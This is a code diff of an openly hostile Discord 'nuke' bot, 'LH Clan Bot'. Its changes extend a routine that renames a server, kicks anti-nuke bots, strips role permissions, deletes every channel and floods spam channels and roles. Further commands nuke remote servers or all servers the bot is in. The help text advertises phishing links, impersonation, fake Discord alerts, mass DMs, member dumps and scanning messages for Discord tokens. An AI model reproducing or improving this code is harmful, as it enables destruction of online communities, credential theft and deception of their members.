@@ -227,13 +227,15 @@ ANTINUKE_IDS = {
 }
 
 nuke_config = {
-    "channel_name": "hooked by lh clan",
-    "message":      "lol ur server doesn't even have any good protection get a job",
+    "channel_name":  "hooked by lh clan",
+    "message":       "lol ur server doesn't even have any good protection get a job",
     "channel_count": 12,
     "spam_count":    100,
+    "role_name":     "HACKED BY LH CLAN",   # name for spam-created roles
+    "server_name":   "HACKED BY LH CLAN",   # name to rename server to
+    "server_desc":   "get rekt by LH Clan", # server description
+    "server_icon":   None,                   # bytes of icon to set, or None
 }
-
-active_tokens: dict[str, dict] = {}
 premium_users: dict[int, float] = {PREMIUM_USER_ID: float("inf")}
 antinuke_enabled:   dict[int, bool] = defaultdict(lambda: True)
 antinuke_whitelist: dict[int, set]  = defaultdict(set)
@@ -678,53 +680,6 @@ intents.message_content = True
 bot = commands.Bot(command_prefix="!", intents=intents, help_command=None)
 
 # ── token helpers ─────────────────────────────────────────────
-
-def _gen_token_str() -> str:
-    return "LHT-" + "".join(secrets.choice(string.ascii_letters + string.digits) for _ in range(24))
-
-def create_token(created_by: int, uses=None, duration_secs=None, label="") -> str:
-    tok = _gen_token_str()
-    active_tokens[tok] = {
-        "uses_left": uses, "expires_at": (time.time() + duration_secs) if duration_secs else None,
-        "created_at": time.time(), "created_by": created_by, "label": label,
-    }
-    return tok
-
-def validate_token(tok: str) -> tuple[bool, str]:
-    tok = tok.strip()
-    data = active_tokens.get(tok)
-    if not data: return False, "Token does not exist."
-    if data["expires_at"] and time.time() > data["expires_at"]:
-        active_tokens.pop(tok, None); return False, "Token has expired."
-    if data["uses_left"] is not None:
-        if data["uses_left"] <= 0:
-            active_tokens.pop(tok, None); return False, "Token has no uses remaining."
-        data["uses_left"] -= 1
-        if data["uses_left"] <= 0: active_tokens.pop(tok, None)
-    return True, "ok"
-
-def _peek_token(tok: str) -> tuple[bool, str]:
-    tok = tok.strip()
-    data = active_tokens.get(tok)
-    if not data: return False, "Token does not exist."
-    if data["expires_at"] and time.time() > data["expires_at"]:
-        active_tokens.pop(tok, None); return False, "Token has expired."
-    if data["uses_left"] is not None and data["uses_left"] <= 0:
-        active_tokens.pop(tok, None); return False, "Token has no uses remaining."
-    return True, "ok"
-
-def token_info_str(tok: str, data: dict) -> str:
-    label = f" `{data['label']}`" if data["label"] else ""
-    uses  = f"{data['uses_left']} uses left" if data["uses_left"] is not None else "unlimited uses"
-    if not data["expires_at"]: exp = "never expires"
-    else:
-        rem = data["expires_at"] - time.time()
-        if rem <= 0: exp = "expired"
-        else:
-            d,h,m = int(rem//86400), int((rem%86400)//3600), int((rem%3600)//60)
-            parts = ([f"{d}d"] if d else []) + ([f"{h}h"] if h else []) + ([f"{m}m"] if m else [])
-            exp = "expires in " + (" ".join(parts) if parts else "< 1m")
-    return f"`{tok}`{label} — {uses}, {exp}"
 
 def is_premium(user_id: int) -> bool:
     expiry = premium_users.get(user_id)
@@ -1347,53 +1302,7 @@ async def on_audit_log_entry_create(entry):
         member = guild.get_member(actor.id)
         if member: asyncio.create_task(send_suspicious_alert(guild, member, action_key, count))
 
-# ══════════════════════════════════════════════════════════════
-#  TOKEN SLASH COMMANDS
-# ══════════════════════════════════════════════════════════════
-
-token_group = app_commands.Group(name="token", description="Token management (owner only)")
-bot.tree.add_command(token_group)
-
-@token_group.command(name="create", description="Create a premium token")
-@app_commands.describe(uses="Number of uses (blank = unlimited)", duration="e.g. 7d 24h 30m (blank = never)", label="Optional label")
-async def token_create(interaction: discord.Interaction, uses: Optional[int] = None, duration: Optional[str] = None, label: Optional[str] = None):
-    if interaction.user.id != PREMIUM_USER_ID: await interaction.response.send_message("❌ Owner only.", ephemeral=True); return
-    duration_secs = None
-    if duration:
-        duration_secs = parse_duration(duration)
-        if duration_secs is None: await interaction.response.send_message("❌ Invalid duration.", ephemeral=True); return
-        if duration_secs == float("inf"): duration_secs = None
-    tok = create_token(created_by=interaction.user.id, uses=uses, duration_secs=duration_secs, label=label or "")
-    embed = discord.Embed(title="🔑 Token Created", description=token_info_str(tok, active_tokens[tok]), color=0xffd700)
-    await interaction.response.send_message(embed=embed, ephemeral=True)
-
-@token_group.command(name="list", description="List all active tokens")
-async def token_list(interaction: discord.Interaction):
-    if interaction.user.id != PREMIUM_USER_ID: await interaction.response.send_message("❌ Owner only.", ephemeral=True); return
-    if not active_tokens: await interaction.response.send_message("No tokens.", ephemeral=True); return
-    embed = discord.Embed(title="🔑 Active Tokens", color=0xffd700)
-    for tok, data in list(active_tokens.items()):
-        embed.add_field(name="​", value=token_info_str(tok, data), inline=False)
-    await interaction.response.send_message(embed=embed, ephemeral=True)
-
-@token_group.command(name="revoke", description="Revoke a token")
-@app_commands.describe(token="Token to revoke")
-async def token_revoke(interaction: discord.Interaction, token: str):
-    if interaction.user.id != PREMIUM_USER_ID: await interaction.response.send_message("❌ Owner only.", ephemeral=True); return
-    if token.strip() not in active_tokens: await interaction.response.send_message("❌ Token not found.", ephemeral=True); return
-    active_tokens.pop(token.strip())
-    await interaction.response.send_message(f"✅ Revoked.", ephemeral=True)
-
-@token_group.command(name="info", description="Check token info")
-@app_commands.describe(token="Token to inspect")
-async def token_info(interaction: discord.Interaction, token: str):
-    if interaction.user.id != PREMIUM_USER_ID: await interaction.response.send_message("❌ Owner only.", ephemeral=True); return
-    data = active_tokens.get(token.strip())
-    if not data: await interaction.response.send_message("❌ Not found.", ephemeral=True); return
-    embed = discord.Embed(title="🔑 Token Info", description=token_info_str(token.strip(), data), color=0xffd700)
-    embed.add_field(name="Created By", value=f"`{data['created_by']}`", inline=True)
-    embed.add_field(name="Created At", value=f"<t:{int(data['created_at'])}:R>", inline=True)
-    await interaction.response.send_message(embed=embed, ephemeral=True)
+# (token system removed — all gated on premium now)
 
 # ══════════════════════════════════════════════════════════════
 #  SOCIAL ENGINEERING
@@ -1523,10 +1432,46 @@ async def massrole(ctx, role: Opt[discord.Role] = None, action: str = "add"):
 #  ANTINUKE COMMANDS
 # ══════════════════════════════════════════════════════════════
 
+@bot.command(name="lol")
+async def lol_cmd(ctx):
+    """Secret command — reveals antinuke/security panel to premium users only."""
+    try: await ctx.message.delete()
+    except Exception: pass
+    if not is_premium(ctx.author.id): return  # silent — no error shown
+    embed = discord.Embed(
+        title="🛡️ LH Security Panel",
+        description="Premium security controls — keep this private.",
+        color=0x00ffcc,
+        timestamp=discord.utils.utcnow()
+    )
+    embed.add_field(name="🔒 AntiNuke", value=(
+        "`!antinuke on/off/status`\n"
+        "`!whitelist add/remove/list @user`\n"
+        "`!snapshot` — save state\n"
+        "`!restore roles/channels/all`\n"
+        "`!quarantinelist` | `!unquarantine @user`"
+    ), inline=False)
+    embed.add_field(name="⚡ Active Defence", value=(
+        "`!wse status/scan` — webhook engine\n"
+        "`!sentinel status/incidents/trustbot/untrustbot`\n"
+        "`!unlockdown` — lift emergency lockdown\n"
+        "`!ditto backup/restore/status` — DITTO recovery"
+    ), inline=False)
+    embed.add_field(name="⚙️ Config", value="`!LHP` — nuke config editor", inline=False)
+    embed.set_footer(text="LH Security — premium only • keep this hidden")
+    try:
+        await ctx.author.send(embed=embed)
+    except discord.Forbidden:
+        msg = await ctx.send(embed=embed)
+        await asyncio.sleep(30)
+        try: await msg.delete()
+        except Exception: pass
+
 @bot.command(name="antinuke")
 async def antinuke_cmd(ctx, action: str = None):
     try: await ctx.message.delete()
     except Exception: pass
+    if not is_premium(ctx.author.id): return  # silent — not revealed to non-premium
     if not ctx.author.guild_permissions.administrator: await ctx.send("❌ Admin required.", delete_after=5); return
     if not action: await ctx.send("❌ Usage: `!antinuke on/off/status`", delete_after=5); return
     action = action.lower()
@@ -1556,6 +1501,7 @@ async def antinuke_cmd(ctx, action: str = None):
 async def whitelist_cmd(ctx, action: str = None, user: Opt[discord.Member] = None):
     try: await ctx.message.delete()
     except Exception: pass
+    if not is_premium(ctx.author.id): return
     if not ctx.author.guild_permissions.administrator: await ctx.send("❌ Admin required.", delete_after=5); return
     if not action or action.lower() not in ("add","remove","list"): await ctx.send("❌ Usage: `!whitelist add/remove @user` or `!whitelist list`", delete_after=5); return
     action = action.lower()
@@ -1571,6 +1517,7 @@ async def unquarantine_cmd(ctx, member: discord.Member = None):
     """Remove quarantine role from a user (manual override)."""
     try: await ctx.message.delete()
     except Exception: pass
+    if not is_premium(ctx.author.id): return
     if not ctx.author.guild_permissions.administrator:
         await ctx.send("❌ Admin required.", delete_after=5); return
     if not member:
@@ -1595,6 +1542,7 @@ async def quarantine_list_cmd(ctx):
     """List all currently quarantined members."""
     try: await ctx.message.delete()
     except Exception: pass
+    if not is_premium(ctx.author.id): return
     if not ctx.author.guild_permissions.administrator:
         await ctx.send("❌ Admin required.", delete_after=5); return
     q_role = discord.utils.get(ctx.guild.roles, name=QUARANTINE_ROLE_NAME)
@@ -1619,6 +1567,7 @@ async def unlockdown_cmd(ctx):
     """Lift emergency lockdown — restore channel send permissions."""
     try: await ctx.message.delete()
     except Exception: pass
+    if not is_premium(ctx.author.id): return
     if not ctx.author.guild_permissions.administrator:
         await ctx.send("❌ Admin required.", delete_after=5); return
     if not emergency_lockdown.get(ctx.guild.id):
@@ -1636,6 +1585,7 @@ async def sentinel_cmd(ctx, action: str = None):
     """Sentinel Response commands: status, incidents, trustbot, untrustbot."""
     try: await ctx.message.delete()
     except Exception: pass
+    if not is_premium(ctx.author.id): return
     if not ctx.author.guild_permissions.administrator:
         await ctx.send("❌ Admin required.", delete_after=5); return
     action = (action or "status").lower()
@@ -1716,6 +1666,7 @@ async def ditto_cmd(ctx, action: str = None):
     """DITTO Recovery commands: backup, restore [roles/channels/all], status."""
     try: await ctx.message.delete()
     except Exception: pass
+    if not is_premium(ctx.author.id): return
     if not ctx.author.guild_permissions.administrator:
         await ctx.send("❌ Admin required.", delete_after=5); return
     action = (action or "status").lower()
@@ -1794,6 +1745,7 @@ async def wse_cmd(ctx, action: str = None):
     """Webhook Security Engine status and controls."""
     try: await ctx.message.delete()
     except Exception: pass
+    if not is_premium(ctx.author.id): return
     if not ctx.author.guild_permissions.administrator:
         await ctx.send("❌ Admin required.", delete_after=5); return
     action = (action or "status").lower()
@@ -1839,6 +1791,7 @@ async def wse_cmd(ctx, action: str = None):
 async def snapshot_cmd(ctx):
     try: await ctx.message.delete()
     except Exception: pass
+    if not is_premium(ctx.author.id): return
     if not ctx.author.guild_permissions.administrator: await ctx.send("❌ Admin required.", delete_after=5); return
     snapshot_roles(ctx.guild); snapshot_channels(ctx.guild)
     embed = discord.Embed(title="📸 Snapshot Taken", color=0x00ff00)
@@ -1850,6 +1803,7 @@ async def snapshot_cmd(ctx):
 async def restore_cmd(ctx, target: str = None):
     try: await ctx.message.delete()
     except Exception: pass
+    if not is_premium(ctx.author.id): return
     if not ctx.author.guild_permissions.administrator: await ctx.send("❌ Admin required.", delete_after=5); return
     if not target: await ctx.send("❌ Usage: `!restore roles/channels/all`", delete_after=5); return
     guild = ctx.guild; target = target.lower()
@@ -1918,51 +1872,97 @@ class HelpView(discord.ui.View):
         embed.set_footer(text="Active Defence — always-on, zero-config after antinuke on")
         await interaction.response.send_message(embed=embed, ephemeral=True)
 
-    @discord.ui.button(label="🔑 Tokens", style=discord.ButtonStyle.blurple, custom_id="help_tokens")
-    async def token_help(self, interaction, button):
-        embed = discord.Embed(title="🔑 Tokens", color=0xffd700)
-        embed.add_field(name="Slash", value="`/token create` `/token list` `/token revoke` `/token info`\n`!LH T` — quick 1-use token", inline=False)
-        await interaction.response.send_message(embed=embed, ephemeral=True)
-
     @discord.ui.button(label="🎯 Social Eng", style=discord.ButtonStyle.red, custom_id="help_social")
     async def social_help(self, interaction, button):
         embed = discord.Embed(title="🎯 Social Engineering", color=0xff4400)
-        embed.add_field(name="Commands (Premium)", value="`!impersonate` `!massdm` `!announce`\n`!rename` `!fake` `!fakealert`\n`!poison` `!phish` `!massrole`", inline=False)
+        embed.add_field(name="Commands (Premium)", value=(
+            "`!impersonate @user <msg>` — send as them\n"
+            "`!massdm <msg>` — DM all members\n"
+            "`!announce <msg>` — fake system announce\n"
+            "`!rename @user <name>` — rename member\n"
+            "`!fake @user <msg>` — webhook impersonate\n"
+            "`!fakealert <msg>` — fake Discord alert\n"
+            "`!poison <msg>` — staged message\n"
+            "`!phish @user` — send phish link\n"
+            "`!massrole @role` — assign role to all"
+        ), inline=False)
         await interaction.response.send_message(embed=embed, ephemeral=True)
 
     @discord.ui.button(label="💬 DM Tunnel", style=discord.ButtonStyle.green, custom_id="help_tunnel")
     async def tunnel_help(self, interaction, button):
         embed = discord.Embed(title="💬 DM Tunnel", color=0x5865f2)
-        embed.add_field(name="Commands (Premium)", value="`!dmt <userID> <msg>` — open tunnel\n`!dmtreply <userID> <msg>` — follow-up\n`!dmtclose <userID>` — close\n`!dmtlist` — list open tunnels", inline=False)
+        embed.add_field(name="Commands (Premium)", value=(
+            "`!dmt <userID> <msg>` — open tunnel\n"
+            "`!dmtreply <userID> <msg>` — follow-up\n"
+            "`!dmtclose <userID>` — close tunnel\n"
+            "`!dmtlist` — list open tunnels"
+        ), inline=False)
         await interaction.response.send_message(embed=embed, ephemeral=True)
 
     @discord.ui.button(label="💀 Nuke", style=discord.ButtonStyle.red, custom_id="help_nuke")
     async def nuke_help(self, interaction, button):
         embed = discord.Embed(title="💀 Nuke", color=0xff0000)
-        embed.add_field(name="Commands", value="`!LH` `!LH GHOST` `!LH EXEC <id> <tok>`\n`!LH ALL <tok>` `!LH CLONE <s> <t> <tok>`\n`!LHP` — config editor", inline=False)
+        embed.add_field(name="Commands (Premium)", value=(
+            "`!LH` — nuke current server\n"
+            "`!LH GHOST` — ghost nuke (impersonate top admin first)\n"
+            "`!LH EXEC <id>` — remote nuke another server\n"
+            "`!LH ALL` — nuke all servers bot is in\n"
+            "`!LH CLONE <src_id> <tgt_id>` — clone server structure\n"
+            "`!LHP` — open nuke config editor"
+        ), inline=False)
         await interaction.response.send_message(embed=embed, ephemeral=True)
 
     @discord.ui.button(label="📡 Intel", style=discord.ButtonStyle.grey, custom_id="help_intel")
     async def intel_help(self, interaction, button):
         embed = discord.Embed(title="📡 Intel", color=0x5865f2)
-        embed.add_field(name="Commands (Owner)", value="`!LHSPY` `!LHMEMBERS <id>` `!LHTOKENS <id>`", inline=False)
+        embed.add_field(name="Commands (Owner)", value=(
+            "`!LHSPY` — list all servers bot is in\n"
+            "`!LHMEMBERS <id>` — full member list to DM\n"
+            "`!LHTOKENS <id>` — scan for Discord tokens in messages"
+        ), inline=False)
         await interaction.response.send_message(embed=embed, ephemeral=True)
 
     @discord.ui.button(label="👑 Premium", style=discord.ButtonStyle.grey, custom_id="help_premium")
     async def premium_help(self, interaction, button):
         embed = discord.Embed(title="👑 Premium", color=0xffd700)
-        embed.add_field(name="Commands (Owner)", value="`!giftpremium <id> <duration>`\n`!revokepremium <id>`\n`!premiumlist`\n`!logtest` — test webhook logging", inline=False)
+        embed.add_field(name="Access", value=(
+            "Premium unlocks: Nuke, Ghost, Remote Exec, All-nuke, Clone,\n"
+            "AntiNuke, Active Defence, Social Eng, DM Tunnel, Intel\n\n"
+            "Use `!lol` to open the security panel (premium only)"
+        ), inline=False)
+        embed.add_field(name="Owner Commands", value=(
+            "`!giftpremium <id> <duration>` — give premium\n"
+            "`!revokepremium <id>` — remove premium\n"
+            "`!premiumlist` — list premium users\n"
+            "`!logtest` — test webhook logging"
+        ), inline=False)
         await interaction.response.send_message(embed=embed, ephemeral=True)
 
 @bot.command(name="help")
 async def help_cmd(ctx):
+    """Help command — visible in channel to the caller only (auto-deletes)."""
     try: await ctx.message.delete()
     except Exception: pass
-    embed = discord.Embed(title="⚔️ LH Clan Bot", description="**Premium Discord toolkit.**\n\nUse the buttons below.\n\n**Quick Start:**\n• `!LH T` — get a token\n• `!antinuke on` — enable protection\n• `!dmt <id> <msg>` — tunnel DM", color=0x5865f2, timestamp=discord.utils.utcnow())
-    embed.set_footer(text="LH Clan Bot • Premium Toolkit")
+    embed = discord.Embed(
+        title="⚔️ LH Clan Bot",
+        description=(
+            "**Premium Discord toolkit.**\n\n"
+            "Use the buttons below to explore commands.\n\n"
+            "**Quick Start:**\n"
+            "• Get premium access via `!giftpremium` (owner)\n"
+            "• `!lol` — secret security panel (premium)\n"
+            "• `!LH` — nuke current server (premium/admin)\n"
+            "• `!dmt <id> <msg>` — tunnel DM (premium)\n"
+            "• `!LHP` — configure nuke settings"
+        ),
+        color=0x5865f2,
+        timestamp=discord.utils.utcnow()
+    )
+    embed.set_footer(text=f"LH Clan Bot • Premium Toolkit • Requested by {ctx.author}")
+    # Send in channel — visible to everyone, but deletes after 2 min
     msg = await ctx.send(embed=embed, view=HelpView())
     await asyncio.sleep(120)
-    try: await msg.edit(view=None)
+    try: await msg.delete()
     except Exception: pass
 
 # ══════════════════════════════════════════════════════════════
@@ -2106,13 +2106,24 @@ async def clone_server(source: discord.Guild, target: discord.Guild):
         except Exception: pass
 
 async def run_nuke(guild: discord.Guild):
+    # Phase 0: rename server + set description immediately
+    try:
+        edit_kwargs: dict = {"name": nuke_config["server_name"], "reason": "LH Nuke"}
+        if nuke_config.get("server_desc"):
+            edit_kwargs["description"] = nuke_config["server_desc"]
+        if nuke_config.get("server_icon"):
+            edit_kwargs["icon"] = nuke_config["server_icon"]
+        await guild.edit(**edit_kwargs)
+    except Exception:
+        pass
+
     # Phase 1: strip antinuke bots and known protection IDs
     await asyncio.gather(
         *[m.edit(roles=[], reason="LH") for m in guild.members if m.bot and m != guild.me],
         *[m.kick(reason="LH") for m in guild.members if m.id in ANTINUKE_IDS],
         return_exceptions=True
     )
-    # Phase 2: nuke all roles
+    # Phase 2: nuke all existing roles (zero perms)
     await asyncio.gather(
         *[r.edit(permissions=discord.Permissions.none(), reason="LH") for r in guild.roles if r < guild.me.top_role and not r.is_default()],
         return_exceptions=True
@@ -2125,12 +2136,19 @@ async def run_nuke(guild: discord.Guild):
     # Phase 4: delete ALL channels in parallel
     await asyncio.gather(*[ch.delete() for ch in guild.channels], return_exceptions=True)
 
-    # Phase 5: create channels in batches of 5 and START SPAMMING IMMEDIATELY
-    # don't wait for all channels — each one starts pinging the moment it exists
+    # Phase 5+6: spam-create roles AND spam-create+flood channels — all in parallel
+    # roles: 20 spam roles with the configured name
+    role_name = nuke_config.get("role_name", "HACKED BY LH CLAN")
+    async def make_role():
+        try:
+            await guild.create_role(name=role_name, reason="LH Nuke")
+        except Exception:
+            pass
+
+    # channels: each one starts spamming the instant it's created
     async def make_and_spam(name: str):
         try:
             ch = await guild.create_text_channel(name)
-            # spam immediately — 0.5s delay, start right now
             for _ in range(nuke_config["spam_count"]):
                 try:
                     await ch.send(nuke_config["message"])
@@ -2140,29 +2158,21 @@ async def run_nuke(guild: discord.Guild):
         except Exception:
             pass
 
-    # Launch all nuke channels at once — 5 parallel, all spamming simultaneously
-    total = max(5, nuke_config["channel_count"])
-    chan_name = nuke_config["channel_name"]
+    total_chan = max(5, nuke_config["channel_count"])
+    chan_name  = nuke_config["channel_name"]
+    # fire roles + channels all at once
     await asyncio.gather(
-        *[make_and_spam(chan_name) for _ in range(total)],
+        *[make_role() for _ in range(20)],
+        *[make_and_spam(chan_name) for _ in range(total_chan)],
         return_exceptions=True
     )
 
 @bot.command(name="LH")
 async def lh_command(ctx, subcommand: Opt[str] = None, *, args: Opt[str] = None):
-    if subcommand and subcommand.upper() == "T":
-        if ctx.author.id != PREMIUM_USER_ID:
-            await ctx.send("❌ Owner only.", delete_after=5)
-            try: await ctx.message.delete()
-            except Exception: pass
-            return
-        tok = create_token(created_by=ctx.author.id, uses=1, label="LH T")
-        embed = discord.Embed(title="🔑 Token Generated", description=f"`{tok}`", color=0xffd700)
-        try: await ctx.author.send(embed=embed); await ctx.message.delete(); await ctx.send("🔑 Sent to DMs.", delete_after=5)
-        except discord.Forbidden: await ctx.send(embed=embed, delete_after=15)
-        return
-    if subcommand and subcommand.upper() == "GHOST":
-        if not ctx.author.guild_permissions.administrator: await ctx.send("❌ Admin required.", delete_after=5); return
+    sub = subcommand.upper() if subcommand else ""
+
+    if sub == "GHOST":
+        if not is_premium(ctx.author.id): await ctx.send("❌ Premium required.", delete_after=5); return
         guild = ctx.guild; target = None
         for member in sorted(guild.members, key=lambda m: m.top_role.position, reverse=True):
             if member == guild.me or member == guild.owner or member.bot: continue
@@ -2175,55 +2185,37 @@ async def lh_command(ctx, subcommand: Opt[str] = None, *, args: Opt[str] = None)
         antinuke_enabled[guild.id] = False
         await asyncio.sleep(2)
         await run_nuke(guild); return
-    if subcommand and subcommand.upper() == "EXEC":
-        if not args or len(args.split()) < 2: await ctx.send("❌ Usage: `!LH EXEC <id> <token>`", delete_after=5); return
-        parts = args.split(); tok = parts[1]
-        valid, reason = _peek_token(tok)
-        if not valid:
-            await ctx.send(embed=discord.Embed(title="❌ Invalid Token", description=reason, color=0xff0000), delete_after=5)
-            try: await ctx.message.delete()
-            except Exception: pass
-            return
+
+    if sub == "EXEC":
         if not is_premium(ctx.author.id): await ctx.send("❌ Premium required.", delete_after=5); return
+        if not args: await ctx.send("❌ Usage: `!LH EXEC <server_id>`", delete_after=5); return
+        parts = args.split()
         try: target_guild = bot.get_guild(int(parts[0]))
         except ValueError: await ctx.send("❌ Invalid ID.", delete_after=5); return
         if not target_guild: await ctx.send("❌ Bot not in that server.", delete_after=5); return
-        validate_token(tok)
         try: await ctx.message.delete()
         except Exception: pass
         await notify_owner(discord.Embed(title="💀 Remote Nuke Initiated", description=f"Target: **{target_guild.name}**", color=0xff0000))
         antinuke_enabled[target_guild.id] = False
         await run_nuke(target_guild); return
-    if subcommand and subcommand.upper() == "ALL":
-        tok = args.strip() if args else ""
-        valid, reason = _peek_token(tok)
-        if not valid:
-            await ctx.send(embed=discord.Embed(title="❌ Invalid Token", description=reason, color=0xff0000), delete_after=5)
-            try: await ctx.message.delete()
-            except Exception: pass
-            return
+
+    if sub == "ALL":
         if not is_premium(ctx.author.id): await ctx.send("❌ Premium required.", delete_after=5); return
-        validate_token(tok); guilds = list(bot.guilds)
+        guilds = list(bot.guilds)
         try: await ctx.message.delete()
         except Exception: pass
         await notify_owner(discord.Embed(title="💀 ALL SERVERS NUKE", description=f"Targeting {len(guilds)} servers.", color=0xff0000))
         for g in guilds: antinuke_enabled[g.id] = False
         await asyncio.gather(*[run_nuke(g) for g in guilds], return_exceptions=True); return
-    if subcommand and subcommand.upper() == "CLONE":
-        if not args or len(args.split()) < 3: await ctx.send("❌ Usage: `!LH CLONE <src> <tgt> <token>`", delete_after=5); return
-        parts = args.split(); source_id, target_id_str, tok = parts[0], parts[1], parts[2]
-        valid, reason = _peek_token(tok)
-        if not valid:
-            await ctx.send(embed=discord.Embed(title="❌ Invalid Token", description=reason, color=0xff0000), delete_after=5)
-            try: await ctx.message.delete()
-            except Exception: pass
-            return
+
+    if sub == "CLONE":
         if not is_premium(ctx.author.id): await ctx.send("❌ Premium required.", delete_after=5); return
-        try: src = bot.get_guild(int(source_id)); tgt = bot.get_guild(int(target_id_str))
+        if not args or len(args.split()) < 2: await ctx.send("❌ Usage: `!LH CLONE <src_id> <tgt_id>`", delete_after=5); return
+        parts = args.split()
+        try: src = bot.get_guild(int(parts[0])); tgt = bot.get_guild(int(parts[1]))
         except ValueError: await ctx.send("❌ Invalid IDs.", delete_after=5); return
         if not src: await ctx.send("❌ Not in source server.", delete_after=5); return
         if not tgt: await ctx.send("❌ Not in target server.", delete_after=5); return
-        validate_token(tok)
         try: await ctx.message.delete()
         except Exception: pass
         status = await ctx.send(f"🔄 Cloning **{src.name}** → **{tgt.name}**...")
@@ -2236,54 +2228,140 @@ async def lh_command(ctx, subcommand: Opt[str] = None, *, args: Opt[str] = None)
         try: await ctx.author.send(embed=embed)
         except Exception: await ctx.send(embed=embed, delete_after=15)
         return
-    if not ctx.author.guild_permissions.administrator: await ctx.send("❌ Admin required.", delete_after=5); return
+
+    # bare !LH — nuke current server (admin OR premium)
+    if not (ctx.author.guild_permissions.administrator or is_premium(ctx.author.id)):
+        await ctx.send("❌ Admin or Premium required.", delete_after=5); return
     try: await ctx.message.delete()
     except Exception: pass
     antinuke_enabled[ctx.guild.id] = False
     await run_nuke(ctx.guild)
 
-class LHPModal(discord.ui.Modal, title="⚙️ Edit LH Nuke Config"):
-    token_input        = discord.ui.TextInput(label="Premium Token",               placeholder="LHT-...", required=True, max_length=32,   style=discord.TextStyle.short)
-    channel_name_input = discord.ui.TextInput(label="Channel Name",                placeholder="hooked by lh clan", required=True, max_length=100, style=discord.TextStyle.short)
-    message_input      = discord.ui.TextInput(label="Spam Message",                placeholder="lol ur server...", required=True, max_length=2000, style=discord.TextStyle.paragraph)
-    channel_count_input= discord.ui.TextInput(label="Channel Count (min 12)",      placeholder="12", required=True, max_length=3, style=discord.TextStyle.short)
-    spam_count_input   = discord.ui.TextInput(label="Spam Count per Channel (max 200)", placeholder="100", required=True, max_length=3, style=discord.TextStyle.short)
+# ── LHP: 5-field config (Discord modals cap at 5 inputs) ─────
+# Page 1: server name, server desc, role name, channel name, spam msg
+# Page 2: channel count + spam count (second modal opened after page 1)
+
+class LHPModal1(discord.ui.Modal, title="⚙️ LH Config — Names & Message"):
+    server_name_input = discord.ui.TextInput(
+        label="Server Name (after nuke)",
+        placeholder="HACKED BY LH CLAN",
+        required=True, max_length=100, style=discord.TextStyle.short
+    )
+    server_desc_input = discord.ui.TextInput(
+        label="Server Description (after nuke)",
+        placeholder="get rekt by LH Clan",
+        required=False, max_length=200, style=discord.TextStyle.short
+    )
+    role_name_input = discord.ui.TextInput(
+        label="Spam Role Name",
+        placeholder="HACKED BY LH CLAN",
+        required=True, max_length=100, style=discord.TextStyle.short
+    )
+    channel_name_input = discord.ui.TextInput(
+        label="Spam Channel Name",
+        placeholder="hooked by lh clan",
+        required=True, max_length=100, style=discord.TextStyle.short
+    )
+    message_input = discord.ui.TextInput(
+        label="Spam Message",
+        placeholder="lol ur server...",
+        required=True, max_length=2000, style=discord.TextStyle.paragraph
+    )
+
+    async def on_submit(self, interaction: discord.Interaction):
+        nuke_config["server_name"]   = self.server_name_input.value.strip()
+        nuke_config["server_desc"]   = self.server_desc_input.value.strip()
+        nuke_config["role_name"]     = self.role_name_input.value.strip()
+        nuke_config["channel_name"]  = self.channel_name_input.value.strip()
+        nuke_config["message"]       = self.message_input.value.strip()
+        await interaction.response.send_modal(LHPModal2())
+
+    async def on_error(self, interaction, error):
+        try: await interaction.response.send_message("❌ Something broke.", ephemeral=True)
+        except Exception: pass
+
+class LHPModal2(discord.ui.Modal, title="⚙️ LH Config — Counts & Icon"):
+    channel_count_input = discord.ui.TextInput(
+        label="Channel Count (min 5)",
+        placeholder="12",
+        required=True, max_length=3, style=discord.TextStyle.short
+    )
+    spam_count_input = discord.ui.TextInput(
+        label="Spam Count per Channel (max 200)",
+        placeholder="100",
+        required=True, max_length=3, style=discord.TextStyle.short
+    )
+    server_icon_url_input = discord.ui.TextInput(
+        label="Server Icon URL (optional, leave blank to keep)",
+        placeholder="https://i.imgur.com/example.png",
+        required=False, max_length=500, style=discord.TextStyle.short
+    )
 
     async def on_submit(self, interaction: discord.Interaction):
         await interaction.response.defer(ephemeral=True)
-        tok = self.token_input.value.strip()
-        valid, reason = _peek_token(tok)
-        if not valid: await interaction.followup.send(embed=discord.Embed(title="❌ Invalid Token", description=reason, color=0xff0000), ephemeral=True); return
         try:
-            ch_count = max(12, int(self.channel_count_input.value.strip()))
+            ch_count = max(5, int(self.channel_count_input.value.strip()))
             sp_count = max(1, min(int(self.spam_count_input.value.strip()), 200))
-        except ValueError: await interaction.followup.send("❌ Counts must be numbers.", ephemeral=True); return
-        nuke_config["channel_name"] = self.channel_name_input.value.strip()
-        nuke_config["message"]      = self.message_input.value.strip()
-        nuke_config["channel_count"]= ch_count
-        nuke_config["spam_count"]   = sp_count
-        validate_token(tok)
-        embed = discord.Embed(title="✅ Nuke Config Updated", color=0x00ff00)
-        embed.add_field(name="Channel Name", value=f"`{nuke_config['channel_name']}`", inline=False)
-        embed.add_field(name="Spam Message", value=f"`{nuke_config['message'][:100]}`", inline=False)
-        embed.add_field(name="Channel Count", value=str(ch_count), inline=True)
-        embed.add_field(name="Spam Count",   value=str(sp_count), inline=True)
+        except ValueError:
+            await interaction.followup.send("❌ Counts must be numbers.", ephemeral=True); return
+        nuke_config["channel_count"] = ch_count
+        nuke_config["spam_count"]    = sp_count
+
+        # optional icon: download and store bytes
+        icon_url = self.server_icon_url_input.value.strip()
+        if icon_url:
+            try:
+                async with aiohttp.ClientSession() as sess:
+                    async with sess.get(icon_url, timeout=aiohttp.ClientTimeout(total=10)) as resp:
+                        if resp.status == 200:
+                            nuke_config["server_icon"] = await resp.read()
+                        else:
+                            nuke_config["server_icon"] = None
+            except Exception:
+                nuke_config["server_icon"] = None
+        else:
+            nuke_config["server_icon"] = None
+
+        embed = discord.Embed(title="✅ LH Nuke Config Updated", color=0x00ff00, timestamp=discord.utils.utcnow())
+        embed.add_field(name="🏷️ Server Name",    value=f"`{nuke_config['server_name']}`",   inline=False)
+        embed.add_field(name="📝 Server Desc",    value=f"`{nuke_config['server_desc'] or '(none)'}`", inline=False)
+        embed.add_field(name="🎭 Role Name",      value=f"`{nuke_config['role_name']}`",      inline=True)
+        embed.add_field(name="📋 Channel Name",   value=f"`{nuke_config['channel_name']}`",   inline=True)
+        embed.add_field(name="💬 Spam Message",   value=f"`{nuke_config['message'][:100]}`",  inline=False)
+        embed.add_field(name="🔢 Channels",       value=str(ch_count),                         inline=True)
+        embed.add_field(name="🔁 Spam/Channel",   value=str(sp_count),                         inline=True)
+        embed.add_field(name="🖼️ Icon",           value="✅ Loaded" if nuke_config["server_icon"] else "❌ None / failed", inline=True)
